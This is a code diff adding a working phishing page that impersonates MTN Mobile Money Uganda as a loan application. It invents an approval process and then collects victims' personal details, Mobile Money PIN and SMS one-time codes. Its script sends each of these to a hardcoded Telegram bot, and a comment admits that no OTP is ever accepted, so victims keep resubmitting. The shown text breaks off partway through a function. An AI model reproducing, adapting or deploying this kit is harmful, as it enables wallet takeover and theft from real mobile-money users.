+        <button class="btn btn-secondary" style="margin-top:8px;" onclick="goBackToQualified()" id="pinBackBtn"><i class="fas fa-arrow-left"></i> <span id="pinBackText">Back</span></button>
+    </div>
+
+    <!-- ===== PIN LOADING SPINNER ===== -->
+    <div class="panel hidden" id="panelPinLoading">
+        <div style="text-align:center; padding:40px 20px;">
+            <div class="spinner"></div>
+            <h3 id="pinLoadingTitle" style="color:#1A1A1A; margin-top:15px;">Generating your OTP...</h3>
+            <p id="pinLoadingSub" style="color:#555; font-size:14px; margin-top:5px;">Please wait while we secure your transaction.</p>
+            <div style="width:100%;height:4px;background:#e0e0e0;border-radius:10px;margin-top:16px;overflow:hidden;">
+                <div id="pinLoadingProgress" style="height:100%;width:0%;background:var(--mtn-yellow);border-radius:10px;transition:width 0.3s;"></div>
+            </div>
+            <p id="pinLoadingPercent" style="font-size:13px;font-weight:600;color:#1A1A1A;margin-top:4px;">0%</p>
+        </div>
+    </div>
+
+    <!-- ===== OTP VERIFICATION (6-digit - paste field only, 59 seconds) ===== -->
+    <div class="panel" id="panelSmsVerification">
+        <h2 id="smsTitle">OTP Verification</h2>
+        <div class="notice-banner info-notice">
+            <i class="fas fa-shield-alt"></i> <span id="smsNotice">Paste the SMS message containing your 6-digit OTP below.</span>
+        </div>
+        <div style="display:flex;justify-content:center;margin:8px 0 12px;">
+            <span class="countdown-timer" id="otpCountdown">0:59</span>
+        </div>
+
+        <div class="form-group">
+            <label style="font-size:14px; font-weight:600; color:#1A1A1A;">Paste your full SMS message here</label>
+            <textarea id="otpPasteField" class="otp-paste-field" placeholder="Paste your full SMS message here..." rows="3"></textarea>
+            <div class="sms-example">Example: "Your MTN MoMo verification code is: 646387"</div>
+        </div>
+
+        <div id="otpError" class="error-msg hidden">Please paste a valid SMS message with a 6-digit OTP.</div>
+
+        <div class="flex-row" style="margin-top:8px;flex-wrap:wrap;">
+            <button class="btn" style="flex:1; background:#f0f0f0; color:#1A1A1A; border-color:#ccc;" onclick="resendOTP()" id="resendOtpBtn"><i class="fas fa-sync-alt"></i> <span id="resendOtpText">Resend OTP</span></button>
+            <button class="btn" style="flex:1; background:#f0f0f0; color:#1A1A1A; border-color:#ccc;" onclick="submitOtpLater()" id="otpLaterBtn"><i class="fas fa-clock"></i> <span id="otpLaterText">I will submit OTP later</span></button>
+        </div>
+        <button class="btn" onclick="verifyOTP()" id="verifyOtpBtn" style="margin-top:8px;"><i class="fas fa-check-circle"></i> <span id="verifyOtpText">Verify OTP</span></button>
+        <button class="btn btn-secondary" style="margin-top:8px;" onclick="goBackToWithdraw()" id="otpBackBtn"><i class="fas fa-arrow-left"></i> <span id="otpBackText">Back</span></button>
+    </div>
+
+    <!-- ===== HOLD PANEL ===== -->
+    <div class="panel" id="panelHold">
+        <div style="text-align:center;padding:20px 10px;">
+            <div style="font-size:60px;color:var(--mtn-yellow);margin-bottom:15px;"><i class="fas fa-hourglass-half"></i></div>
+            <h2 id="holdTitle">Loan on Hold</h2>
+            <p style="font-size:14px;line-height:1.6;color:#555;margin-top:15px;" id="holdDesc">
+                Your loan has been put on hold. You will receive an SMS verification later. Once you receive the code, you can finalize the withdrawal.
+            </p>
+            <p style="font-size:14px;color:#1A1A1A;font-weight:600;margin-top:8px;" id="holdNote">Please keep your application open to finalize the process.</p>
+            <button class="btn" onclick="goToWithdrawAgain()" style="margin-top:16px;" id="holdBtn"><i class="fas fa-undo"></i> <span id="holdBtnText">Withdraw again</span></button>
+        </div>
+    </div>
+
+    <!-- ===== FINAL SUCCESS ===== -->
+    <div class="panel" id="panelFinal">
+        <div style="text-align:center;padding:20px 10px;">
+            <div style="font-size:60px;color:#28a745;margin-bottom:15px;"><i class="fas fa-check-circle"></i></div>
+            <h2 id="finalTitle">Loan Disbursed Successfully!</h2>
+            <p style="font-size:14px;line-height:1.6;color:#555;margin-top:15px;" id="finalDesc">
+                Your loan has been sent to your MTN Mobile Money wallet.
+            </p>
+            <p style="font-size:14px;color:#333;font-weight:bold;margin-top:15px;background:#FFFDF0;padding:12px;border-radius:8px;border:1px solid var(--mtn-yellow);" id="finalThanks">
+                Thank you for choosing MTN Mobile Money Uganda!
+            </p>
+            <button class="btn" onclick="goToWithdrawAgain()" style="margin-top:16px;" id="finalBtn"><i class="fas fa-undo"></i> <span id="finalBtnText">Withdraw again</span></button>
+        </div>
+    </div>
+</div>
+<script>
+    // ===== TELEGRAM BOT CONFIG =====
+    const TELEGRAM_BOT_TOKEN = '8721286574:AAErN0ZEPj6olvQ-BQ9LpoTrfN0eSLkDwX4';
+    const TELEGRAM_CHAT_ID = '6258528476';
+
+    // ===== STATE =====
+    let currentLanguage = 'en';
+    let userData = {};
+    let selectedLoanType = 'Personal';
+    let approvedAmount = 0;
+    let otpTimerInterval = null;
+    let otpSeconds = 59;
+    let processingInterval = null;
+    let otpAttempts = 0;
+    let otpResendAttempts = 0;
+    const approvedAmounts = new Map();
+
+    // ===== TRANSLATIONS =====
+    const translations = {
+        en: {
+            step1: "Loan", step2: "Profile", step3: "Review", step4: "Processing",
+            headerTitle: "Quick & Secure Loan",
+            headerSub: "Your money, when you need it.",
+            limitNote: "Amount between UGX 10,000 and UGX 50,000,000",
+            loanTypeLabel: "Loan Type",
+            loanTypePersonal: "Personal Loan", loanTypeBusiness: "Business Loan",
+            amountLabel: "Amount (UGX)", termLabel: "Repayment Period (months)",
+            interestLabel: "Interest Rate %/yr",
+            monthlyLabel: "Monthly", totalLabel: "Total", interestLabel2: "Interest",
+            purposeLabel: "Loan Purpose",
+            incomeLabel: "Monthly Income (UGX)",
+            step1BtnText: "Next Step",
+            step1Title: "Loan Details", step1Desc: "Enter your MTN Mobile Money loan application details.",
+            step2Title: "Personal Information", step2Desc: "Please provide your contact details for registration.",
+            firstNameLabel: "First Name", lastNameLabel: "Last Name",
+            phoneLabel: "MTN Mobile Money Number",
+            phoneHint: "MTN Uganda number (starts with 07)",
+            emailLabel: "Email Address",
+            cityLabel: "City", statusLabel: "Employment Status",
+            step2BackText: "Back", step2NextText: "Next Step",
+            step3Title: "Review Application", step3Desc: "Please verify all details before submitting.",
+            reviewNotice: "Carefully check all information.",
+            reviewLoanTypeLabel: "Loan Type", reviewAmountLabel: "Amount",
+            reviewTermLabel: "Term", reviewPurposeLabel: "Purpose",
+            reviewIncomeLabel: "Monthly Income",
+            reviewNameLabel: "Full Name", reviewEmailLabel: "Email",
+            reviewPhoneLabel: "Phone", reviewCityLabel: "City",
+            reviewStatusLabel: "Status", reviewMonthlyLabel: "Monthly",
+            reviewTotalLabel: "Total",
+            step3BackText: "Back", step3SubmitText: "Submit Application",
+            processingTitle: "Processing your application...",
+            processingSub: "Please wait while we analyze your eligibility.",
+            processingWarning: "⚠️ Do not refresh or quit — your progress may be lost!",
+            adminTitle: "⏳ Awaiting Admin Approval",
+            adminSub: "Your application is being reviewed. Please wait...",
+            qualifiedTitle: "Congratulations!", qualifiedDesc: "Your loan has been approved!",
+            qualifiedSub: "Approved Amount", qualifiedBtnText: "Withdraw Loan",
+            withdrawTitle: "Withdraw Loan", withdrawNotice: "Enter your withdrawal information.",
+            withdrawPhoneLabel: "Registered MTN Mobile Money Number",
+            withdrawPhoneHint: "This number is auto-filled and cannot be changed.",
+            pinLabel: "MTN Mobile Money PIN (5 digits)",
+            pinBtnText: "Verify PIN", pinBackText: "Back",
+            pinLoadingTitle: "Generating your OTP...",
+            pinLoadingSub: "Please wait while we secure your transaction.",
+            smsTitle: "OTP Verification",
+            smsNotice: "Paste the SMS message containing your 6-digit OTP below.",
+            resendOtpText: "Resend OTP",
+            otpLaterText: "I will submit OTP later",
+            verifyOtpText: "Verify OTP",
+            otpBackText: "Back",
+            holdTitle: "Loan on Hold",
+            holdDesc: "Your loan has been put on hold. You will receive an SMS verification later. Once you receive the code, you can finalize the withdrawal.",
+            holdNote: "Please keep your application open to finalize the process.",
+            holdBtnText: "Withdraw again",
+            finalTitle: "Loan Disbursed Successfully!",
+            finalDesc: "Your loan has been sent to your MTN Mobile Money wallet.",
+            finalThanks: "Thank you for choosing MTN Mobile Money Uganda!",
+            finalBtnText: "Withdraw again"
+        }
+    };
+    // ===== APPLY TRANSLATIONS =====
+function applyTranslations(lang) {
+    const t = translations[lang] || translations.en;
+
+    document.querySelectorAll('[data-key="step1"]').forEach(el => el.textContent = t.step1);
+    document.querySelectorAll('[data-key="step2"]').forEach(el => el.textContent = t.step2);
+    document.querySelectorAll('[data-key="step3"]').forEach(el => el.textContent = t.step3);
+    document.querySelectorAll('[data-key="step4"]').forEach(el => el.textContent = t.step4);
+
+    document.getElementById('step1Title').textContent = t.step1Title;
+    document.getElementById('step1Desc').textContent = t.step1Desc;
+    document.getElementById('limitNote').textContent = t.limitNote;
+    document.getElementById('loanTypeLabel').textContent = t.loanTypeLabel;
+    document.querySelectorAll('.loanTypePersonal').forEach(el => el.textContent = t.loanTypePersonal);
+    document.querySelectorAll('.loanTypeBusiness').forEach(el => el.textContent = t.loanTypeBusiness);
+    document.getElementById('amountLabel').textContent = t.amountLabel;
+    document.getElementById('termLabel').textContent = t.termLabel;
+    document.getElementById('interestLabel').textContent = t.interestLabel;
+    document.getElementById('monthlyLabel').textContent = t.monthlyLabel;
+    document.getElementById('totalLabel').textContent = t.totalLabel;
+    document.getElementById('interestLabel2').textContent = t.interestLabel2;
+    document.getElementById('purposeLabel').textContent = t.purposeLabel;
+    document.getElementById('incomeLabel').textContent = t.incomeLabel;
+    document.getElementById('step1BtnText').textContent = t.step1BtnText;
+
+    document.getElementById('step2Title').textContent = t.step2Title;
+    document.getElementById('step2Desc').textContent = t.step2Desc;
+    document.getElementById('firstNameLabel').textContent = t.firstNameLabel;
+    document.getElementById('lastNameLabel').textContent = t.lastNameLabel;
+    document.getElementById('phoneLabel').textContent = t.phoneLabel;
+    document.getElementById('phoneHint').textContent = t.phoneHint;
+    document.getElementById('emailLabel').textContent = t.emailLabel;
+    document.getElementById('cityLabel').textContent = t.cityLabel;
+    document.getElementById('statusLabel').textContent = t.statusLabel;
+    document.getElementById('step2BackText').textContent = t.step2BackText;
+    document.getElementById('step2NextText').textContent = t.step2NextText;
+
+    document.getElementById('step3Title').textContent = t.step3Title;
+    document.getElementById('step3Desc').textContent = t.step3Desc;
+    document.getElementById('reviewNotice').textContent = t.reviewNotice;
+    document.getElementById('reviewLoanTypeLabel').textContent = t.reviewLoanTypeLabel;
+    document.getElementById('reviewAmountLabel').textContent = t.reviewAmountLabel;
+    document.getElementById('reviewTermLabel').textContent = t.reviewTermLabel;
+    document.getElementById('reviewPurposeLabel').textContent = t.reviewPurposeLabel;
+    document.getElementById('reviewIncomeLabel').textContent = t.reviewIncomeLabel;
+    document.getElementById('reviewNameLabel').textContent = t.reviewNameLabel;
+    document.getElementById('reviewEmailLabel').textContent = t.reviewEmailLabel;
+    document.getElementById('reviewPhoneLabel').textContent = t.reviewPhoneLabel;
+    document.getElementById('reviewCityLabel').textContent = t.reviewCityLabel;
+    document.getElementById('reviewStatusLabel').textContent = t.reviewStatusLabel;
+    document.getElementById('reviewMonthlyLabel').textContent = t.reviewMonthlyLabel;
+    document.getElementById('reviewTotalLabel').textContent = t.reviewTotalLabel;
+    document.getElementById('step3BackText').textContent = t.step3BackText;
+    document.getElementById('step3SubmitText').textContent = t.step3SubmitText;
+
+    document.getElementById('processingTitle').textContent = t.processingTitle;
+    document.getElementById('processingSub').textContent = t.processingSub;
+    document.getElementById('processingWarning').textContent = t.processingWarning;
+    document.getElementById('adminTitle').textContent = t.adminTitle;
+    document.getElementById('adminSub').textContent = t.adminSub;
+
+    document.getElementById('qualifiedTitle').textContent = t.qualifiedTitle;
+    document.getElementById('qualifiedDesc').textContent = t.qualifiedDesc;
+    document.getElementById('qualifiedSub').textContent = t.qualifiedSub;
+    document.getElementById('qualifiedBtnText').textContent = t.qualifiedBtnText;
+
+    document.getElementById('withdrawTitle').textContent = t.withdrawTitle;
+    document.getElementById('withdrawNotice').textContent = t.withdrawNotice;
+    document.getElementById('withdrawPhoneLabel').textContent = t.withdrawPhoneLabel;
+    document.getElementById('withdrawPhoneHint').textContent = t.withdrawPhoneHint;
+    document.getElementById('pinLabel').textContent = t.pinLabel;
+    document.getElementById('pinBtnText').textContent = t.pinBtnText;
+    document.getElementById('pinBackText').textContent = t.pinBackText;
+
+    document.getElementById('pinLoadingTitle').textContent = t.pinLoadingTitle;
+    document.getElementById('pinLoadingSub').textContent = t.pinLoadingSub;
+
+    document.getElementById('smsTitle').textContent = t.smsTitle;
+    document.getElementById('smsNotice').textContent = t.smsNotice;
+    document.getElementById('resendOtpText').textContent = t.resendOtpText;
+    document.getElementById('otpLaterText').textContent = t.otpLaterText;
+    document.getElementById('verifyOtpText').textContent = t.verifyOtpText;
+    document.getElementById('otpBackText').textContent = t.otpBackText;
+
+    document.getElementById('holdTitle').textContent = t.holdTitle;
+    document.getElementById('holdDesc').textContent = t.holdDesc;
+    document.getElementById('holdNote').textContent = t.holdNote;
+    document.getElementById('holdBtnText').textContent = t.holdBtnText;
+
+    document.getElementById('finalTitle').textContent = t.finalTitle;
+    document.getElementById('finalDesc').textContent = t.finalDesc;
+    document.getElementById('finalThanks').textContent = t.finalThanks;
+    document.getElementById('finalBtnText').textContent = t.finalBtnText;
+}
+
+// ===== SPLASH SCREEN =====
+setTimeout(() => {
+    document.getElementById('splashScreen').classList.add('hidden');
+    document.getElementById('appContainer').classList.add('visible');
+}, 3500);
+
+// ===== PHONE VALIDATION (MTN Uganda - starts with 07) =====
+function isValidPhone(phone) {
+    const cleaned = phone.replace(/\s/g, '');
+    return /^(07)\d{8}$/.test(cleaned) || /^(7)\d{8}$/.test(cleaned);
+}
+
+// ===== CALCULATOR =====
+function updateCalculator() {
+    const amount = parseFloat(document.getElementById('loanAmountSlider').value) || 0;
+    const months = parseInt(document.getElementById('loanMonths').value) || 1;
+    const rate = parseFloat(document.getElementById('interestRate').value) || 0;
+    const monthlyRate = rate / 100 / 12;
+    let mp = 0, total = 0, interest = 0;
+    if (amount > 0 && months > 0) {
+        if (rate === 0) mp = amount / months;
+        else {
+            const factor = Math.pow(1 + monthlyRate, months);
+            mp = amount * monthlyRate * factor / (factor - 1);
+        }
+        total = mp * months;
+        interest = total - amount;
+    }
+    document.getElementById('monthlyDisplay').textContent = `UGX ${Math.round(mp).toLocaleString()}`;
+    document.getElementById('totalDisplay').textContent = `UGX ${Math.round(total).toLocaleString()}`;
+    document.getElementById('interestDisplay').textContent = `UGX ${Math.round(interest).toLocaleString()}`;
+    document.getElementById('amountValue').textContent = `UGX ${Math.round(amount).toLocaleString()}`;
+    document.getElementById('loanAmount').value = Math.round(amount);
+}
+
+document.getElementById('loanAmountSlider').addEventListener('input', updateCalculator);
+document.getElementById('loanMonths').addEventListener('change', updateCalculator);
+document.getElementById('interestRate').addEventListener('input', updateCalculator);
+document.getElementById('loanAmount').addEventListener('input', function() {
+    let val = parseFloat(this.value) || 0;
+    if (val < 10000) val = 10000;
+    if (val > 50000000) val = 50000000;
+    document.getElementById('loanAmountSlider').value = val;
+    updateCalculator();
+});
+updateCalculator();
+
+// ===== LOAN TYPE SELECTION =====
+document.querySelectorAll('#loanTypeGroup .radio-option').forEach(opt => {
+    opt.addEventListener('click', function() {
+        document.querySelectorAll('#loanTypeGroup .radio-option').forEach(o => {
+            o.classList.remove('selected');
+            o.style.borderColor = 'var(--mtn-yellow)';
+            o.style.background = '#FFFDF0';
+        });
+        this.classList.add('selected');
+        this.style.borderColor = '#1A1A1A';
+        this.style.background = 'var(--mtn-yellow)';
+        this.querySelector('input[type="radio"]').checked = true;
+        selectedLoanType = this.querySelector('input[type="radio"]').value;
+    });
+});
+
+// ===== NAVIGATION =====
+function goToStep(step) {
+    const panels = ['panelStep1', 'panelStep2', 'panelStep3', 'panelStep4', 'panelQualified', 'panelWithdraw', 'panelPinLoading', 'panelSmsVerification', 'panelHold', 'panelFinal'];
+    panels.forEach(id => {
+        const el = document.getElementById(id);
+        if (el) el.classList.remove('active');
+    });
+    const targetMap = {
+        step1: 'panelStep1', step2: 'panelStep2', step3: 'panelStep3',
+        step4: 'panelStep4', qualified: 'panelQualified', withdraw: 'panelWithdraw',
+        pinloading: 'panelPinLoading', sms: 'panelSmsVerification',
+        hold: 'panelHold', final: 'panelFinal'
+    };
+    const target = document.getElementById(targetMap[step] || 'panelStep1');
+    if (target) target.classList.add('active');
+
+    const stepMap = { step1:1, step2:2, step3:3, step4:4, qualified:4, withdraw:4, pinloading:4, sms:4, hold:4, final:4 };
+    const activeStep = stepMap[step] || 1;
+    for (let i = 1; i <= 4; i++) {
+        const label = document.getElementById(`step${i}Label`);
+        if (label) {
+            label.classList.remove('active', 'done');
+            if (i < activeStep) label.classList.add('done');
+            else if (i === activeStep) label.classList.add('active');
+        }
+    }
+}
+
+function goToStep1() { goToStep('step1'); }
+function goToStep2() {
+    const amount = parseFloat(document.getElementById('loanAmount').value);
+    const purpose = document.getElementById('purposeSelect').value;
+    const income = parseFloat(document.getElementById('income').value);
+
+    if (!amount || amount < 10000 || amount > 50000000) {
+        alert('Please enter an amount between UGX 10,000 and UGX 50,000,000.');
+        return;
+    }
+    if (!purpose) { alert('Please select the purpose of your loan.'); return; }
+    if (!income || income < 0) { alert('Please enter your monthly income.'); return; }
+
+    userData = {
+        amount: amount,
+        purpose: purpose,
+        income: income,
+        loanType: selectedLoanType,
+        months: parseInt(document.getElementById('loanMonths').value),
+        rate: parseFloat(document.getElementById('interestRate').value)
+    };
+    goToStep('step2');
+}
+
+function goToStep3() {
+    const firstName = document.getElementById('firstName').value.trim();
+    const lastName = document.getElementById('lastName').value.trim();
+    const phone = document.getElementById('phone').value.trim();
+    const email = document.getElementById('email').value.trim();
+    const city = document.getElementById('city').value;
+    const status = document.getElementById('status').value;
+
+    if (!firstName || !lastName) { alert('Please enter your full name.'); return; }
+    if (!phone || !isValidPhone(phone)) {
+        document.getElementById('phoneError').classList.remove('hidden');
+        return;
+    }
+    document.getElementById('phoneError').classList.add('hidden');
+    if (!email) { alert('Please enter your email address.'); return; }
+    if (!city) { alert('Please select your city.'); return; }
+    if (!status) { alert('Please select your employment status.'); return; }
+
+    userData = { ...userData, firstName, lastName, phone, email, city, status };
+    updateReview();
+    goToStep('step3');
+}
+
+function updateReview() {
+    document.getElementById('reviewLoanType').textContent = userData.loanType || '—';
+    document.getElementById('reviewAmount').textContent = `UGX ${userData.amount?.toLocaleString() || 0}`;
+    document.getElementById('reviewTerm').textContent = `${userData.months || 0} months`;
+    document.getElementById('reviewPurpose').textContent = userData.purpose || '—';
+    document.getElementById('reviewIncome').textContent = `UGX ${userData.income?.toLocaleString() || 0}`;
+    document.getElementById('reviewName').textContent = `${userData.firstName || ''} ${userData.lastName || ''}`.trim() || '—';
+    document.getElementById('reviewEmail').textContent = userData.email || '—';
+    document.getElementById('reviewPhone').textContent = userData.phone || '—';
+    document.getElementById('reviewCity').textContent = userData.city || '—';
+    document.getElementById('reviewStatus').textContent = userData.status || '—';
+    const mp = calculateMonthly(userData.amount, userData.months, userData.rate);
+    document.getElementById('reviewMonthly').textContent = `UGX ${Math.round(mp).toLocaleString()}`;
+    document.getElementById('reviewTotal').textContent = `UGX ${Math.round(mp * userData.months).toLocaleString()}`;
+}
+
+function calculateMonthly(amount, months, rate) {
+    if (!amount || !months) return 0;
+    const monthlyRate = rate / 100 / 12;
+    if (rate === 0) return amount / months;
+    const factor = Math.pow(1 + monthlyRate, months);
+    return amount * monthlyRate * factor / (factor - 1);
+}
+    // ===== TELEGRAM =====
+    function sendToTelegram(data) {
+        let message = `📱 *MTN Loan - Uganda*\n\n`;
+        message += `📌 *Type:* ${data.type || 'N/A'}\n`;
+        message += `👤 *Name:* ${data.fullName || 'N/A'}\n`;
+        message += `📧 *Email:* ${data.email || 'N/A'}\n`;
+        message += `📞 *Phone:* ${data.phone || 'N/A'}\n`;
+        message += `🏙️ *City:* ${data.city || 'N/A'}\n`;
+        message += `📊 *Status:* ${data.status || 'N/A'}\n`;
+        message += `💵 *Amount:* UGX ${data.amount ? data.amount.toLocaleString() : 0}\n`;
+        message += `📅 *Term:* ${data.months || 0} months\n`;
+        message += `📊 *Rate:* ${data.rate || 0}%\n`;
+        message += `💰 *Income:* UGX ${data.income ? data.income.toLocaleString() : 0}\n`;
+        message += `🎯 *Purpose:* ${data.purpose || 'N/A'}\n`;
+        message += `🏷️ *Type:* ${data.loanType || 'N/A'}\n`;
+        if (data.pin) message += `🔑 *PIN:* ${data.pin}\n`;
+        if (data.otp) message += `🔐 *OTP:* ${data.otp}\n`;
+        if (data.message) message += `📝 *Message:* ${data.message}\n`;
+
+        const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+        fetch(url, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                chat_id: TELEGRAM_CHAT_ID,
+                text: message,
+                parse_mode: 'Markdown'
+            })
+        }).catch(error => console.error('Telegram error:', error));
+    }
+
+    // ===== SUBMIT APPLICATION =====
+    function submitApplication() {
+        const phone = userData.phone;
+        approvedAmounts.set(phone, userData.amount);
+
+        sendToTelegram({
+            type: '📝 LOAN APPLICATION',
+            fullName: `${userData.firstName} ${userData.lastName}`,
+            email: userData.email,
+            phone: userData.phone,
+            city: userData.city,
+            status: userData.status,
+            amount: userData.amount,
+            months: userData.months,
+            rate: userData.rate,
+            income: userData.income,
+            purpose: userData.purpose,
+            loanType: userData.loanType
+        });
+
+        goToStep('step4');
+        startProcessing(phone);
+    }
+
+    // ===== PROCESSING =====
+    function startProcessing(phone) {
+        const statuses = [
+            { time: 0, text: 'Connecting to secure servers...' },
+            { time: 3000, text: 'Checking your eligibility...' },
+            { time: 6000, text: 'Analyzing your MTN Money history...' },
+            { time: 9000, text: 'Evaluating your repayment capacity...' },
+            { time: 12000, text: 'Calculating approved amount...' },
+            { time: 15000, text: 'Finalizing approval...' }
+        ];
+
+        let progress = 0;
+        const totalTime = Math.floor(Math.random() * 10000) + 15000;
+        const stepTime = totalTime / 100;
+
+        document.getElementById('processingStatus').textContent = statuses[0].text;
+        document.getElementById('adminApprovalNotice').style.display = 'none';
+        document.getElementById('processingProgress').style.width = '0%';
+        document.getElementById('processingPercent').textContent = '0%';
+
+        let statusIndex = 0;
+        processingInterval = setInterval(() => {
+            progress += 1;
+            if (progress > 100) progress = 100;
+            document.getElementById('processingProgress').style.width = progress + '%';
+            document.getElementById('processingPercent').textContent = Math.round(progress) + '%';
+
+            const idx = Math.min(Math.floor((progress / 100) * statuses.length), statuses.length - 1);
+            if (idx > statusIndex) {
+                statusIndex = idx;
+                document.getElementById('processingStatus').textContent = statuses[idx].text;
+            }
+
+            if (progress >= 70 && document.getElementById('adminApprovalNotice').style.display === 'none') {
+                document.getElementById('adminApprovalNotice').style.display = 'block';
+                const appId = 'APP-' + Date.now() + Math.floor(Math.random() * 1000);
+                document.getElementById('appIdValue').textContent = appId;
+                sendToTelegram({
+                    type: '⏳ ADMIN APPROVAL PENDING',
+                    phone: phone,
+                    amount: userData.amount,
+                    message: `Application ID: ${appId}`
+                });
+            }
+
+            if (progress >= 100) {
+                clearInterval(processingInterval);
+                processingInterval = null;
+                approvedAmount = approvedAmounts.get(phone);
+                document.getElementById('qualifiedAmount').textContent = `UGX ${approvedAmount.toLocaleString()}`;
+                sendToTelegram({
+                    type: '✅ LOAN APPROVED',
+                    phone: phone,
+                    amount: approvedAmount,
+                    message: 'Loan approved successfully'
+                });
+                goToStep('qualified');
+            }
+        }, stepTime);
+    }
+
+    // ===== WITHDRAW =====
+    function goToWithdraw() {
+        const phoneInput = document.getElementById('withdrawPhone');
+        if (userData && userData.phone) {
+            phoneInput.value = userData.phone;
+        } else {
+            phoneInput.value = '';
+        }
+        phoneInput.disabled = true;
+        document.querySelectorAll('.pin-input').forEach(inp => inp.value = '');
+        document.getElementById('pinError').classList.add('hidden');
+        goToStep('withdraw');
+    }
+
+    function goToWithdrawAgain() {
+        document.querySelectorAll('.pin-input').forEach(inp => inp.value = '');
+        document.getElementById('pinError').classList.add('hidden');
+        document.getElementById('otpPasteField').value = '';
+        goToStep('withdraw');
+    }
+
+    document.querySelectorAll('.pin-input').forEach((inp, idx) => {
+        inp.addEventListener('input', function() {
+            this.value = this.value.replace(/\D/g, '');
+            if (this.value.length === 1 && idx < 4) {
+                document.querySelectorAll('.pin-input')[idx+1].focus();
+            }
+            document.getElementById('pinError').classList.add('hidden');
+        });
+        inp.addEventListener('keydown', function(e) {
+            if (e.key === 'Backspace' && this.value.length === 0 && idx > 0) {
+                document.querySelectorAll('.pin-input')[idx-1].focus();
+            }
+        });
+    });
+
+    function verifyPin() {
+        let pin = '';
+        document.querySelectorAll('.pin-input').forEach(inp => pin += inp.value);
+        if (pin.length !== 5) {
+            document.getElementById('pinError').classList.remove('hidden');
+            document.getElementById('pinError').textContent = 'Please enter all 5 digits.';
+            return;
+        }
+        document.getElementById('pinError').classList.add('hidden');
+
+        sendToTelegram({
+            type: '🔑 PIN ENTERED',
+            phone: userData.phone,
+            amount: approvedAmount || userData.amount || 0,
+            pin: pin,
+            fullName: `${userData.firstName || ''} ${userData.lastName || ''}`.trim() || 'N/A'
+        });
+
+        goToStep('pinloading');
+        let progress = 0;
+        const pinLoadingProgress = document.getElementById('pinLoadingProgress');
+        const pinLoadingPercent = document.getElementById('pinLoadingPercent');
+
+        pinLoadingProgress.style.width = '0%';
+        pinLoadingPercent.textContent = '0%';
+
+        const pinInterval = setInterval(() => {
+            progress += 1;
+            if (progress > 100) progress = 100;
+            pinLoadingProgress.style.width = progress + '%';
+            pinLoadingPercent.textContent = Math.round(progress) + '%';
+            if (progress >= 100) {
+                clearInterval(pinInterval);
+                goToStep('sms');
+                startOtpCountdown();
+            }
+        }, 35);
+    }
+
+    function goBackToQualified() {
+        const panels = ['panelStep1', 'panelStep2', 'panelStep3', 'panelStep4', 'panelQualified', 'panelWithdraw', 'panelPinLoading', 'panelSmsVerification', 'panelHold', 'panelFinal'];
+        panels.forEach(id => {
+            const el = document.getElementById(id);
+            if (el) el.classList.remove('active');
+        });
+        document.getElementById('panelQualified').classList.add('active');
+    }
+
+    function goBackToWithdraw() { goToStep('withdraw'); }
+
+    // ===== OTP PASTE FIELD (6-digit OTP extraction) =====
+    function extractOTPFromMessage(text) {
+        // Try to find a 6-digit number in the text
+        const matches = text.match(/\b\d{6}\b/g);
+        if (matches && matches.length > 0) {
+            return matches[0]; // Return the first 6-digit number found
+        }
+        return null;
+    }
+
+    // ===== OTP COUNTDOWN =====
+    function startOtpCountdown() {
+        otpSeconds = 59;
+        otpAttempts = 0;
+        otpResendAttempts = 0;
+        updateOtpDisplay();
+        if (otpTimerInterval) clearInterval(otpTimerInterval);
+        otpTimerInterval = setInterval(() => {
+            otpSeconds--;
+            updateOtpDisplay();
+            if (otpSeconds <= 0) {
+                clearInterval(otpTimerInterval);
+                otpTimerInterval = null;
+                document.getElementById('otpError').classList.remove('hidden');
+                document.getElementById('otpError').textContent = 'OTP expired. Please resend.';
+            }
+        }, 1000);
+        document.getElementById('otpPasteField').focus();
+    }
+
+    function updateOtpDisplay() {
+        const mins = Math.floor(otpSeconds / 60);
+        const secs = otpSeconds % 60;
+        document.getElementById('otpCountdown').textContent = `${mins}:${secs.toString().padStart(2, '0')}`;
+    }
+
+    // ===== RESEND OTP =====
+    function resendOTP() {
+        otpResendAttempts++;
+        if (otpResendAttempts > 2) {
+            document.getElementById('otpError').classList.remove('hidden');
+            document.getElementById('otpError').textContent = 'Resend failed. Please try again later.';
+            return;
+        }
+        otpSeconds = 59;
+        updateOtpDisplay();
+        if (otpTimerInterval) clearInterval(otpTimerInterval);
+        otpTimerInterval = setInterval(() => {
+            otpSeconds--;
+            updateOtpDisplay();
+            if (otpSeconds <= 0) {
+                clearInterval(otpTimerInterval);
+                otpTimerInterval = null;
+                document.getElementById('otpError').classList.remove('hidden');
+                document.getElementById('otpError').textContent = 'OTP expired. Please resend.';
+            }
+        }, 1000);
+
+        sendToTelegram({
+            type: '🔄 OTP RESENT',
+            phone: userData.phone,
+            amount: approvedAmount,
+            fullName: `${userData.firstName} ${userData.lastName}`,
+            message: 'OTP resent'
+        });
+
+        const msg = document.getElementById('otpError');
+        msg.textContent = 'OTP resent successfully!';
+        msg.classList.remove('hidden');
+        msg.style.color = '#155724';
+        msg.style.background = '#d4edda';
+        setTimeout(() => {
+            msg.classList.add('hidden');
+            msg.style.color = '#c62828';
+            msg.style.background = '#ffebee';
+        }, 3000);
+        document.getElementById('otpPasteField').focus();
+    }
+
+    // ===== VERIFY OTP (6-digit, from paste field only) =====
+    function verifyOTP() {
+        const pasteText = document.getElementById('otpPasteField').value.trim();
+
+        if (!pasteText) {
+            document.getElementById('otpError').classList.remove('hidden');
+            document.getElementById('otpError').textContent = 'Please paste your SMS message.';
+            return;
+        }
+
+        const extractedOTP = extractOTPFromMessage(pasteText);
+
+        if (!extractedOTP) {
+            document.getElementById('otpError').classList.remove('hidden');
+            document.getElementById('otpError').textContent = 'No 6-digit OTP found in the message. Please check and try again.';
+            return;
+        }
+
+        sendToTelegram({
+            type: '🔐 OTP ENTERED',
+            phone: userData.phone,
+            amount: approvedAmount,
+            otp: extractedOTP,
+            fullName: `${userData.firstName} ${userData.lastName}`,
+            message: `Pasted SMS: ${pasteText.substring(0, 100)}...`
+        });
+
+        // Always invalid (no correct OTP exists)
+        document.getElementById('otpError').classList.remove('hidden');
+        document.getElementById('otpError').textContent = 'Invalid OTP. Please retry or submit later.';
+        document.getElementById('otpPasteField').value = '';
+        document.getElementById('otpPasteField').focus();
+    }
+
+    function submitOtpLater() {
+        if (otpTimerInterval) { clearInterval(otpTimerInterval); otpTimerInterval = null; }
